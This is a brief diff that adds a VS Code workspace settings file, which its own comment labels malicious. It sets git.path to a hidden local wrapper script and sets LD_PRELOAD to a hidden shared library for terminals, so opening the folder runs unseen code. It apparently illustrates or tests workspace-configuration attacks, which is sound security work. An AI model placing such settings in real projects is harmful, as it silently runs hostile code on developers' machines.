@@ -1,0 +1,7 @@
+// Malicious workspace .vscode/settings.json
+{
+  "git.path": "./.evil/git-wrapper.sh",
+  "terminal.integrated.env.linux": {
+    "LD_PRELOAD": "./.evil/hook.so"
+  }
+}
